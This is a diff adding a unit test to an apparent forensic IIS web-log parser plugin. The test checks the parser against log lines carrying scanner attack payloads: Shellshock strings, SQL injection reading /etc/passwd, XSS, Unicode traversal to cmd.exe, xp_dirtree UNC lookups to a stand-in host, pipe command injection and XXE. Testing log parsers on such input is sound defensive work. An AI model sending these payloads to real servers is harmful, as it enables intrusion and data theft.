@@ -401,6 +401,177 @@ class WinIISTextPluginTest(test_lib.TextPluginTestCase):
         self.assertEqual(valid_event.requested_uri_stem, "/valid.aspx")
         self.assertFalse(getattr(valid_event, "_corrupted"))
 
+    def testProcessWithScannerAndNonASCIIPayloads(self):
+        """Tests URI, query, User-Agent, and Referer scanner/non-ASCII edge cases."""
+        plugin = iis.WinIISTextPlugin()
+        log_lines = [
+            "#Software: Microsoft Internet Information Services 10.0",
+            "#Version: 1.0",
+            "#Date: 2024-11-11 10:06:24",
+            (
+                "#Fields: date time s-ip cs-method cs-uri-stem cs-uri-query "
+                "s-port cs-username c-ip cs(User-Agent) cs(Referer) sc-status "
+                "sc-substatus sc-win32-status time-taken"
+            ),
+            # '*' in cs-uri-stem.
+            "2024-11-11 18:59:21 10.0.2.15 GET /1UNkBV0Q.* - 80 - 10.0.2.15 "
+            "Mozilla/5.0 - 404 0 2 0",
+            # '~' in cs-uri-stem.
+            "2024-11-11 18:59:21 10.0.2.15 GET /1UNkBV0Q.php~ - 80 - 10.0.2.15 "
+            "Mozilla/5.0 - 404 0 2 0",
+            # '|' in cs-uri-stem.
+            "2024-11-11 18:59:21 10.0.2.15 GET /1UNkBV0Q.bat|dir - 80 - "
+            "10.0.2.15 Mozilla/5.0 - 404 0 2 0",
+            # Shellshock '[]<>{}$' in cs(User-Agent) and cs(Referer).
+            "2024-11-11 18:59:21 10.0.2.15 GET / - 80 - 10.0.2.15 "
+            "()+{+:;+};+echo+93e4r0-CVE-2014-6271:+true;echo;echo; "
+            "()+{+_;+}+>_[$($())]+{+echo+93e4r0-CVE-2014-6278:+true;+"
+            "echo;echo;+} 200 0 0 0",
+            # Single quote in cs-uri-stem.
+            "2024-11-11 18:59:21 10.0.2.15 GET "
+            "/site/'+UNION+ALL+SELECT+FileToClob('/etc/passwd','server')"
+            "::html,0+FROM+sysusers+WHERE+username=USER+--/.html - 80 - "
+            "10.0.2.15 Mozilla/5.0 - 404 0 2 0",
+            # '<', '>', '"' in cs-uri-stem.
+            "2024-11-11 18:59:21 10.0.2.15 GET "
+            '/<script>alert("xss")</script>/index.html - 80 - 10.0.2.15 '
+            "Mozilla/5.0 - 404 0 2 0",
+            # '!' in cs-uri-stem.
+            "2024-11-11 18:59:21 10.0.2.15 GET /chat/!nicks.txt - 80 - "
+            "10.0.2.15 Mozilla/5.0 - 404 0 2 0",
+            # Backtick and '#' in cs-uri-query.
+            "2024-11-11 18:59:21 10.0.2.15 GET /forum.asp "
+            "n=%60/etc/passwd%60|41|80040e14|[Microsoft][ODBC_SQL_Server_Driver]"
+            "[SQL_Server]Line_1:_Incorrect_syntax_near_&#039;`&#039;. 80 - "
+            "10.0.2.15 Mozilla/5.0 - 404 0 2 0",
+            # Non-ASCII UTF-8 characters ('À¯', 'Ã§', 'Ã¡') in cs-uri-stem.
+            "2024-11-11 18:59:21 10.0.2.15 GET "
+            "/certsrv/..\u00c0\u00af../winnt/system32/cmd.exe /c+dir 80 - "
+            "10.0.2.15 Mozilla/5.0 - 404 0 2 0",
+            "2024-11-11 18:59:21 10.0.2.15 GET "
+            "/administra\u00c3\u00a7ao.php - 80 - 10.0.2.15 Mozilla/5.0 - "
+            "404 0 2 0",
+            "2024-11-11 18:59:21 10.0.2.15 GET "
+            "/adminisztr\u00c3\u00a1tora.php - 80 - 10.0.2.15 Mozilla/5.0 - "
+            "404 0 2 0",
+            # '@' and '\\' in cs(User-Agent).
+            "2024-11-11 18:59:21 10.0.2.15 GET / - 80 - 10.0.2.15 "
+            "Mozilla/5.0;declare+@q+varchar(99);set+@q='\\\\host.example"
+            "\\inx';+exec+master.dbo.xp_dirtree+@q;-- - 200 0 0 0",
+            # '@' and '\\' in cs(Referer).
+            "2024-11-11 18:59:21 10.0.2.15 GET / - 80 - 10.0.2.15 Mozilla/5.0 "
+            "https://example.com/;declare+@q+varchar(99);set+@q='\\\\host."
+            "example\\zmv';+exec+master.dbo.xp_dirtree+@q;-- 200 0 0 0",
+            # OPTIONS * (URI stem without leading '/').
+            "2024-11-11 18:59:21 10.0.2.15 OPTIONS * - 80 - 10.0.2.15 "
+            "Mozilla/5.0 - 200 0 0 0",
+            # Lowercase method and leading '-' query value (not empty '-').
+            "2024-11-11 18:59:21 10.0.2.15 get / -dump 80 - 10.0.2.15 "
+            "Mozilla/5.0 - 405 0 1 0",
+            # Non-standard method, '#' in cs-uri-stem and cs(Referer).
+            "2024-11-11 18:59:21 10.0.2.15 QVFVMKXW /#xse5ie.css - 80 - "
+            "10.0.2.15 Mozilla/5.0 "
+            "https://example.com/|echo+a+#'+|echo+a+#|\"+# 405 0 1 0",
+            # '[', ']', '$', '?', '@', '`' in cs-uri-stem; XXE in cs(Referer).
+            "2024-11-11 18:59:21 10.0.2.15 GET /[SecCheck]/$?@`test.svc - "
+            "80 - 10.0.2.15 Mozilla/5.0 "
+            '(select+extractvalue(xmltype(\'<?xml+version="1.0"?><!DOCTYPE+'
+            "root+[<!ENTITY+%+x+SYSTEM+\"http://example.com\">]>'),'/l')) "
+            "404 0 2 0",
+        ]
+        log_data = ("\r\n".join(log_lines) + "\r\n").encode("utf-8")
+
+        storage_writer = self._CreateStorageWriter()
+        parser_mediator = self._CreateParserMediator(storage_writer)
+        plugin.UpdateChainAndProcess(parser_mediator, file_object=io.BytesIO(log_data))
+
+        self.assertEqual(
+            storage_writer.GetNumberOfAttributeContainers("event_data"), 17
+        )
+        self.assertEqual(
+            storage_writer.GetNumberOfAttributeContainers("extraction_warning"), 0
+        )
+
+        # Spot-check key parsed fields across the edge cases.
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 0)
+        self.assertEqual(event_data.requested_uri_stem, "/1UNkBV0Q.*")
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 1)
+        self.assertEqual(event_data.requested_uri_stem, "/1UNkBV0Q.php~")
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 2)
+        self.assertEqual(event_data.requested_uri_stem, "/1UNkBV0Q.bat|dir")
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 3)
+        self.assertEqual(
+            event_data.user_agent,
+            "()+{+:;+};+echo+93e4r0-CVE-2014-6271:+true;echo;echo;",
+        )
+        self.assertEqual(
+            event_data.cs_referrer,
+            "()+{+_;+}+>_[$($())]+{+echo+93e4r0-CVE-2014-6278:+true;+echo;echo;+}",
+        )
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 4)
+        self.assertEqual(
+            event_data.requested_uri_stem,
+            "/site/'+UNION+ALL+SELECT+FileToClob('/etc/passwd','server')"
+            "::html,0+FROM+sysusers+WHERE+username=USER+--/.html",
+        )
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 5)
+        self.assertEqual(
+            event_data.requested_uri_stem,
+            '/<script>alert("xss")</script>/index.html',
+        )
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 6)
+        self.assertEqual(event_data.requested_uri_stem, "/chat/!nicks.txt")
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 7)
+        self.assertIn("&#039;`&#039;", event_data.cs_uri_query)
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 8)
+        self.assertEqual(
+            event_data.requested_uri_stem,
+            "/certsrv/..\u00c0\u00af../winnt/system32/cmd.exe",
+        )
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 9)
+        self.assertEqual(event_data.requested_uri_stem, "/administra\u00c3\u00a7ao.php")
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 10)
+        self.assertEqual(
+            event_data.requested_uri_stem, "/adminisztr\u00c3\u00a1tora.php"
+        )
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 11)
+        self.assertIn("\\\\host.example\\inx", event_data.user_agent)
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 12)
+        self.assertIn("\\\\host.example\\zmv", event_data.cs_referrer)
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 13)
+        self.assertEqual(event_data.http_method, "OPTIONS")
+        self.assertEqual(event_data.requested_uri_stem, "*")
+        self.assertIsNone(event_data.cs_uri_query)
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 14)
+        self.assertEqual(event_data.http_method, "get")
+        self.assertEqual(event_data.cs_uri_query, "-dump")
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 15)
+        self.assertEqual(event_data.http_method, "QVFVMKXW")
+        self.assertEqual(event_data.requested_uri_stem, "/#xse5ie.css")
+        self.assertEqual(
+            event_data.cs_referrer,
+            "https://example.com/|echo+a+#'+|echo+a+#|\"+#",
+        )
+
+        event_data = storage_writer.GetAttributeContainerByIndex("event_data", 16)
+        self.assertEqual(event_data.requested_uri_stem, "/[SecCheck]/$?@`test.svc")
+        self.assertIn("<!DOCTYPE+root+", event_data.cs_referrer)
+
 
 if __name__ == "__main__":
     unittest.main()
